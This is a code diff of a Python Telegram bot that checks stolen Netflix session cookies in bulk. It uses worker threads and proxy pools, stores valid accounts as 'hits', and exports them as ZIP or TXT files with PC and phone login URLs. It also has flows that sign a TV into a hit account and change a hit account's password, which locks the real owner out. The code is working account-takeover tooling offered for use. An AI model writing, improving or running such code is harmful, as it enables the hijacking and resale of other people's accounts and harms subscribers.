+    await send_results_zip(ctx.bot, update.effective_chat.id, results,
+                           caption=f"📦 <b>{len(results)}</b> hits (ZIP)")
+    await send_results_txt(ctx.bot, update.effective_chat.id, results,
+                           caption=f"📄 <b>{len(results)}</b> hits (TXT)")
 
 
 @restricted
@@ -1075,15 +1185,14 @@ async def cmd_clearhits(update, ctx):
     conn.close()
     ST.hits.clear()
     ST.hit_order.clear()
-    ST.last_zip_job.clear()
+    ST.last_job.clear()
+    ST.jobs_by_no.clear()
     await update.effective_message.reply_text(
         "🧹 <b>All hits cleared.</b>", parse_mode=ParseMode.HTML
     )
 
 
-# ============================================================
-# ==================== CALLBACKS =============================
-# ============================================================
+# ==================== CALLBACKS ====================
 
 async def on_hit_action(update, ctx):
     q = update.callback_query
@@ -1155,25 +1264,42 @@ async def on_hit_action(update, ctx):
     await q.answer()
 
 
-async def on_export_button(update, ctx):
+async def on_result_choice(update, ctx):
     q = update.callback_query
-    job_no = q.data.split(":")[1]
-    job = ST.last_zip_job.get(q.message.chat_id)
-    if not job or job.results is None:
-        await q.answer("No results available", show_alert=True)
+    m = re.match(r"^res:(zip|txt|normal):(\d+)$", q.data)
+    if not m:
+        await q.answer("Invalid")
         return
+    action, job_no_s = m.group(1), m.group(2)
+    job_no = int(job_no_s)
+
+    job = ST.jobs_by_no.get(job_no) or ST.last_job.get(q.message.chat_id)
+    if not job:
+        await q.answer("Results expired", show_alert=True)
+        return
+
     pack = [r for r in job.results if r.status in ("HIT", "ON_HOLD", "FREE")]
     if not pack:
-        await q.answer("No exportable hits in this job", show_alert=True)
+        await q.answer("No results to export", show_alert=True)
         return
-    await q.answer("Sending ZIP…")
-    await send_results_zip(
-        ctx.bot,
-        q.message.chat_id,
-        pack,
-        job_no=job.job_no,
-        caption=f"📦 <b>{len(pack)}</b> accounts · job #{job_no}",
-    )
+
+    chat_id = q.message.chat_id
+
+    if action == "zip":
+        await q.answer("Sending ZIP…")
+        await send_results_zip(
+            ctx.bot, chat_id, pack, job_no=job.job_no,
+            caption=f"📦 <b>Hits_Netflix_{job.job_no}.zip</b>\nChecked: <b>{job.total}</b> · Hits: <b>{job.active}</b>",
+        )
+    elif action == "txt":
+        await q.answer("Sending TXT…")
+        await send_results_txt(
+            ctx.bot, chat_id, pack, job_no=job.job_no,
+            caption=f"📄 <b>Hits_Netflix_{job.job_no}.txt</b>\nIncludes PC & Phone login URLs",
+        )
+    elif action == "normal":
+        await q.answer("Sending normal hit cards…")
+        asyncio.create_task(_send_normal_cards(ctx.bot, chat_id, pack))
 
 
 async def on_nav(update, ctx):
@@ -1183,9 +1309,7 @@ async def on_nav(update, ctx):
         await cmd_hits(update, ctx)
 
 
-# ============================================================
-# ==================== TV FLOW ===============================
-# ============================================================
+# ==================== TV FLOW ====================
 
 @restricted
 async def cmd_tv(update, ctx):
@@ -1244,7 +1368,7 @@ async def _run_tv(update, ctx, hits, code: str):
         )
     finally:
         hb.cancel()
-        with contextlib.suppress(Exception):
+        with contextlib.suppress(BaseException):
             await hb
 
     if success:
@@ -1263,9 +1387,7 @@ async def _run_tv(update, ctx, hits, code: str):
         )
 
 
-# ============================================================
-# ==================== PASSWORD FLOW =========================
-# ============================================================
+# ==================== PASSWORD FLOW ====================
 
 @restricted
 async def cmd_password(update, ctx):
@@ -1326,23 +1448,19 @@ async def _run_pw(update, ctx, hit, old, new):
         await msg.edit_text(f"❌ <b>Failed</b>\n{esc(message)}", parse_mode=ParseMode.HTML)
 
 
-# ============================================================
-# ==================== MENU DISPATCHER =======================
-# ============================================================
+# ==================== MENU DISPATCHER ====================
 
 async def menu_check(update, ctx):
     await update.effective_message.reply_text(
         "🍿 <b>Start a Check</b>\n"
         "━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n"
-        "Send:\n"
-        "• 📁 <b>.txt / .json / .zip file</b>\n"
-        "• 📋 <b>Cookie</b> — paste directly\n"
+        "• 📋 <b>Single cookie</b> → HIT card in chat\n"
+        "• 📁 <b>.txt / .json / .zip</b> → ZIP + TXT + login URLs automatically\n"
         "• 💬 <b>Reply</b> with <code>/check</code>\n\n"
         "<b>Current settings</b>\n"
         f"👥 Workers: <b>{ST.default_threads}</b>\n"
         f"🔄 Retries: <b>{ST.default_retries}</b>\n"
-        f"🌐 Proxies: <b>{len(ST.proxy_pool) or 'direct'}</b>\n"
-        f"📦 Auto-ZIP: <b>{'ON' if ST.auto_zip else 'OFF'}</b>",
+        f"🌐 Proxies: <b>{len(ST.proxy_pool) or 'direct'}</b>",
         parse_mode=ParseMode.HTML,
     )
 
@@ -1357,13 +1475,12 @@ async def menu_settings(update, ctx):
         "━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n"
         f"👥 <b>Workers</b>: {ST.default_threads} / max {MAX_THREADS}\n"
         f"🔄 <b>Retries</b>: {ST.default_retries}\n"
-        f"📦 <b>Auto-ZIP</b>: {'ON' if ST.auto_zip else 'OFF'}\n"
+        f"⏱ <b>Timeout/item</b>: {CHECK_TIMEOUT}s\n"
         f"📦 <b>Max cookies/job</b>: {MAX_COOKIES_PER_JOB}\n\n"
         "━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
         "<b>Commands</b>\n"
         "<code>/threads N</code> — workers\n"
         "<code>/retries N</code> — retries\n"
-        "<code>/autozip on|off</code> — auto zip after check\n"
         "<code>/zip</code> — download last results\n"
         "<code>/clearhits</code> — clear DB",
         parse_mode=ParseMode.HTML,
@@ -1391,9 +1508,7 @@ async def handle_menu_button(update, ctx, text: str):
         await cmd_start(update, ctx)
 
 
-# ============================================================
-# ==================== GENERIC HANDLERS ======================
-# ============================================================
+# ==================== GENERIC HANDLERS ====================
 
 @restricted
 async def handle_document(update, ctx):
@@ -1405,7 +1520,7 @@ async def handle_document(update, ctx):
     if not texts:
         await msg.reply_text(
             "❌ Unsupported or empty file.\n"
-            "Send <code>.txt</code>, <code>.json</code>, or <code>.zip</code> (under 20 MB).",
+            "Send <code>.txt</code>, <code>.json</code>, or <code>.zip</code> (under 25 MB).",
             parse_mode=ParseMode.HTML,
         )
         return
@@ -1420,7 +1535,7 @@ async def handle_document(update, ctx):
     if not cookies:
         await msg.reply_text("❌ No cookies found in that file.")
         return
-    await launch_job(update, ctx, cookies)
+    await launch_job(update, ctx, cookies, mode="bulk", bulk_file=True)
 
 
 @restricted
@@ -1487,26 +1602,25 @@ async def handle_text(update, ctx):
         or "|NetflixId" in text
         or '"NetflixId"' in text
         or '"netflixid"' in text.lower()
+        or "netflixid" in text.lower() and (".netflix.com" in text.lower() or "\t" in text)
     )
     if looks_like_cookie:
         cookies = extract_all_cookies_from_text(text)
-        await launch_job(update, ctx, cookies)
+        mode = "single" if len(cookies) == 1 else "bulk"
+        await launch_job(update, ctx, cookies, mode=mode)
 
 
 async def on_error(update, ctx):
     log.exception("Unhandled error", exc_info=ctx.error)
 
 
-# ============================================================
-# ==================== BOOTSTRAP =============================
-# ============================================================
+# ==================== BOOTSTRAP ====================
 
 async def post_init(app):
-    init_db(DB_PATH)
-    loop = asyncio.get_running_loop()
-    loop.set_default_executor(
-        ThreadPoolExecutor(max_workers=MAX_THREADS, thread_name_prefix="chk")
-    )
+    try:
+        init_db(DB_PATH)
+    except Exception:
+        pass
     await app.bot.set_my_commands(
         [
             ("start", "🏠 Main menu"),
@@ -1521,17 +1635,16 @@ async def post_init(app):
             ("password", "🔐 Change password"),
             ("threads", "👥 Set workers"),
             ("retries", "🔄 Set retries"),
-            ("autozip", "📦 Toggle auto ZIP"),
             ("clearhits", "🧹 Clear hits DB"),
             ("cancel", "❌ Cancel active flow"),
             ("id", "👤 Your ID"),
         ]
     )
     log.info(
-        "Premium UI ready. mode=%s auto_zip=%s workers=%s",
+        "Premium UI ready. mode=%s workers=%s timeout=%ss",
         "OPEN" if not ALLOWED_USER_IDS else "RESTRICTED",
-        ST.auto_zip,
         ST.default_threads,
+        CHECK_TIMEOUT,
     )
 
 
@@ -1556,7 +1669,6 @@ def main():
     app.add_handler(CommandHandler("cancel", cmd_cancel))
     app.add_handler(CommandHandler("threads", cmd_threads))
     app.add_handler(CommandHandler("retries", cmd_retries))
-    app.add_handler(CommandHandler("autozip", cmd_autozip))
     app.add_handler(CommandHandler("proxies", cmd_proxies))
     app.add_handler(CommandHandler("proxy", cmd_proxies))
     app.add_handler(CommandHandler("hits", cmd_hits))
@@ -1567,7 +1679,7 @@ def main():
     app.add_handler(CommandHandler("password", cmd_password))
 
     app.add_handler(CallbackQueryHandler(on_hit_action, pattern=r"^h:"))
-    app.add_handler(CallbackQueryHandler(on_export_button, pattern=r"^zip:"))
+    app.add_handler(CallbackQueryHandler(on_result_choice, pattern=r"^res:"))
     app.add_handler(CallbackQueryHandler(on_nav, pattern=r"^nav:"))
     app.add_handler(CallbackQueryHandler(on_tv_pick, pattern=r"^tvpick:"))
     app.add_handler(CallbackQueryHandler(on_pw_pick, pattern=r"^pwpick:"))
